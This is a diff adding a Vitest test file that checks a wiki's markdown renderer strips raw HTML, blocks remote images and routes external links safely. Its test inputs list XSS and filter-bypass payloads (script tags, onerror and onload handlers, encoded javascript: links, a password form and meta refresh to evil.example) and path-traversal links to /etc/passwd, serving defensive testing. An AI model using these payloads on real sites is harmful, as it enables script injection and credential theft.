@@ -1,0 +1,182 @@
+/**
+ * spec 7.1: Markdown rendered with no raw HTML and no scripts, output
+ * sanitised, remote images blocked, external links behind the leaving step.
+ * Page content is hostile here on purpose.
+ */
+import { describe, expect, it } from "vitest";
+import { renderMarkdown, resolvePath, sanitize } from "./markdown";
+
+const ctx = { bundle: "artifacts:b-1", path: "memory/sales/pricing.md" };
+const render = (md: string, title?: string) => renderMarkdown(md, { ...ctx, ...(title ? { title } : {}) });
+
+/** Every tag in the output, with its attributes. */
+const tags = (out: string) => [...out.matchAll(/<([a-z0-9]+)([^>]*)>/g)].map((m) => ({ name: m[1]!, attrs: m[2]!.trim() }));
+const ALLOWED_TAGS = new Set(["p", "br", "hr", "h2", "h3", "h4", "h5", "h6", "ul", "ol", "li", "blockquote", "pre", "code", "em", "strong", "s", "del", "a", "table", "thead", "tbody", "tr", "th", "td", "div", "span"]);
+
+function expectSafe(out: string) {
+  for (const t of tags(out)) {
+    expect(ALLOWED_TAGS.has(t.name), `tag <${t.name}>`).toBe(true);
+    expect(t.attrs, `<${t.name} ${t.attrs}>`).not.toMatch(/\bon[a-z]+=|style=|src=|srcset=|javascript:|data:|vbscript:/i);
+    for (const href of t.attrs.matchAll(/href="([^"]*)"/g)) expect(href[1]).toMatch(/^(\/b\/|\/leave\?|#)/);
+  }
+  expect(out).not.toMatch(/<(script|iframe|img|object|embed|svg|math|style|link|meta|form|input|base|frame)\b/i);
+}
+
+describe("raw HTML and scripts never get through", () => {
+  const hostile = [
+    "<script>alert(1)</script>",
+    "<img src=x onerror=alert(1)>",
+    '<iframe src="https://evil.example"></iframe>',
+    '<a href="javascript:alert(1)">click</a>',
+    '<div style="position:fixed;inset:0">overlay</div>',
+    "<svg onload=alert(1)><circle/></svg>",
+    "<style>body{display:none}</style>",
+    '<meta http-equiv="refresh" content="0;url=https://evil.example">',
+    "<form action=https://evil.example><input name=pw></form>",
+    "<base href=https://evil.example/>",
+    "<!-- a comment --><b>bold</b>",
+    "```html\n<script>alert(1)</script>\n```",
+    "`<img src=x onerror=alert(1)>`",
+    "&lt;script&gt;alert(1)&lt;/script&gt;",
+    "<scr<script>ipt>alert(1)</script>",
+    "<SCRIPT SRC=//evil.example/x.js></SCRIPT>",
+    '<details open ontoggle=alert(1)>x</details>',
+  ];
+  it.each(hostile)("%s", (input) => {
+    const out = render(input);
+    expectSafe(out);
+    expect(out).not.toMatch(/<(b|details|a)\b[^>]*(onerror|ontoggle|style|javascript)/i);
+  });
+
+  it("shows HTML in a page as text, so the reader still sees what was written", () => {
+    expect(render("<script>alert(1)</script>")).toContain("&lt;script&gt;alert(1)&lt;/script&gt;");
+  });
+});
+
+describe("links", () => {
+  it.each([
+    ["javascript:alert(1)"],
+    ["JaVaScRiPt:alert(1)"],
+    ["java&#115;cript:alert(1)"],
+    ["  javascript:alert(1)"],
+    ["data:text/html,<script>alert(1)</script>"],
+    ["vbscript:msgbox(1)"],
+    ["file:///etc/passwd"],
+    ["ftp://files.example/x"],
+    ["../../../../etc/passwd"],
+    ["../../secrets.txt"],
+  ])("[x](%s) is text, not a link", (href) => {
+    const out = render(`[click me](${href})`);
+    expectSafe(out);
+    expect(out).not.toMatch(/<a\b/);
+    expect(out).toContain("click me");
+  });
+
+  it("an autolink to javascript: is not a link", () => {
+    expect(render("<javascript:alert(1)>")).not.toMatch(/<a\b/);
+  });
+
+  it("external links go to the leaving step, with rel=noopener noreferrer", () => {
+    for (const href of ["https://example.com/a?b=1&c=2", "http://example.com", "//evil.example/x", "mailto:ana@example.com"]) {
+      const out = render(`[out](${href})`);
+      const a = /<a class="ext" href="([^"]+)" rel="noopener noreferrer">out<\/a>/.exec(out);
+      expect(a, href).not.toBeNull();
+      const url = new URL(a![1]!.replace(/&#38;/g, "&"), "https://wiki.test");
+      expect(url.pathname).toBe("/leave");
+      expect(url.searchParams.get("to")).toBe(href.startsWith("//") ? `https:${href}` : href);
+      expect(url.searchParams.get("b")).toBe(ctx.bundle);
+      expect(url.searchParams.get("p")).toBe(ctx.path);
+    }
+  });
+
+  it("bare URLs are linked the same way (linkify)", () => {
+    expect(render("See https://www.example.com/x for more.")).toMatch(/<a class="ext" href="\/leave\?to=https%3A%2F%2Fwww\.example\.com%2Fx&#38;b=[^"]+" rel="noopener noreferrer">https:\/\/www\.example\.com\/x<\/a>/);
+  });
+
+  it("relative links between pages and to sources open in the app", () => {
+    const out = render("[Discounts](discounts.md), [Travel](../people/travel.md#limits), [call](../../raw/2026-12-02-call.md), [top](#why)");
+    expect(out).toContain('<a href="/b/artifacts%3Ab-1/memory/sales/discounts.md">Discounts</a>');
+    expect(out).toContain('<a href="/b/artifacts%3Ab-1/memory/people/travel.md">Travel</a>');
+    expect(out).toContain('<a href="/b/artifacts%3Ab-1/raw/2026-12-02-call.md">call</a>');
+    expect(out).toContain('<a href="#why">top</a>');
+  });
+
+  it("resolves paths and refuses ones that leave memory/ and raw/", () => {
+    expect(resolvePath("memory/a.md", "b%20c.md")).toBe("memory/b c.md");
+    expect(resolvePath("memory/x/a.md", "./../b.md")).toBe("memory/b.md");
+    expect(resolvePath("memory/a.md", "../raw/s.md")).toBe("raw/s.md");
+    expect(resolvePath("memory/a.md", "../../a.md")).toBeNull();
+    expect(resolvePath("memory/a.md", "../other/a.md")).toBeNull();
+    expect(resolvePath("memory/a.md", "%E0%A4%A")).toBeNull();
+    expect(resolvePath("memory/a.md", "a%0Ab.md")).toBeNull();
+  });
+});
+
+describe("images are never loaded", () => {
+  it.each(["https://tracker.example/pixel.png?u=ana", "//tracker.example/p.gif", "http://x.example/a.png", "data:image/png;base64,iVBORw0KGgo="])("![chart](%s)", (src) => {
+    const out = render(`![Price chart](${src})`);
+    expectSafe(out);
+    expect(out).not.toContain("tracker.example");
+    expect(out).not.toContain("x.example");
+    expect(out).toMatch(/<span class="blocked-img">Image not shown: “Price chart”\./);
+  });
+
+  it("says why when the image is from another website", () => {
+    expect(render("![c](https://x.example/a.png)")).toContain("Images from other websites are blocked, because loading them can leak what you read.");
+  });
+
+  it("an image inside a link is still not loaded", () => {
+    const out = render("[![a](https://x.example/a.png)](https://y.example)");
+    expectSafe(out);
+    expect(out).not.toContain("x.example/a.png");
+  });
+});
+
+describe("rendering", () => {
+  it("drops the first heading when it repeats the title, and starts headings at h2", () => {
+    const out = render("# Pricing 2027\n\nText.\n\n## Why\n\n###### Deep", "Pricing 2027");
+    expect(out).not.toContain("Pricing 2027");
+    expect(out).toContain("<h3>Why</h3>");
+    expect(out).toContain("<h6>Deep</h6>");
+    expect(render("# Other\n\nText.", "Pricing 2027")).toContain("<h2>Other</h2>");
+  });
+
+  it("wraps tables for scrolling at phone width and aligns with classes, not style", () => {
+    const out = render("| a | b |\n|:--|--:|\n| 1 | 2 |");
+    expect(out).toContain('<div class="table-wrap"><table>');
+    expect(out).toContain('<th class="al-left">a</th>');
+    expect(out).toContain('<td class="al-right">2</td>');
+    expect(out).not.toContain("style=");
+  });
+
+  it("keeps code, lists, quotes and emphasis", () => {
+    const out = render("1. one\n2. two\n\n> quote\n\n**b** *i* ~~s~~ `c`\n\n```ts\nconst a = 1 < 2;\n```");
+    expect(out).toContain("<ol>");
+    expect(out).toContain("<blockquote>");
+    expect(out).toContain("<strong>b</strong> <em>i</em> <s>s</s> <code>c</code>");
+    expect(out).toContain('<pre><code class="language-ts">const a = 1 &lt; 2;');
+  });
+
+  it("drops whole-line HTML comments (the generated pages' note)", () => {
+    expect(render("# Log\n<!-- generated by 10x Wiki after every change; do not edit -->\n\ntext")).not.toContain("generated by");
+  });
+});
+
+describe("sanitize", () => {
+  it("keeps only allowed tags and attributes, balanced", () => {
+    expect(sanitize('<p onclick="x">a<b>b</b><div>c</div><span class="blocked-img">d</span>')).toBe('<p>abc<span class="blocked-img">d</span></p>');
+    expect(sanitize('<a href="https://evil.example">x</a>')).toBe("<a>x</a>");
+    expect(sanitize('<a href="/b/x/memory/a.md" class="evil">x</a>')).toBe('<a href="/b/x/memory/a.md">x</a>');
+    expect(sanitize('<a href="&#47;&#47;evil.example">x</a>')).toBe("<a>x</a>");
+    expect(sanitize('<code class="language-js" onmouseover="x">y</code>')).toBe('<code class="language-js">y</code>');
+    expect(sanitize("<p>unclosed")).toBe("<p>unclosed</p>");
+    expect(sanitize("</p>stray")).toBe("stray");
+  });
+
+  it("shows anything that is not a well-formed tag as text", () => {
+    expect(sanitize("<img src=x onerror=alert(1)>")).toBe("&#60;img src=x onerror=alert(1)&#62;");
+    expect(sanitize("a < b > c")).toBe("a &#60; b &#62; c");
+    expect(sanitize("a < b")).toBe("a &lt; b");
+    expect(sanitize('<a href="x" onclick=alert(1)>')).toBe("&#60;a href=&#34;x&#34; onclick=alert(1)&#62;");
+  });
+});
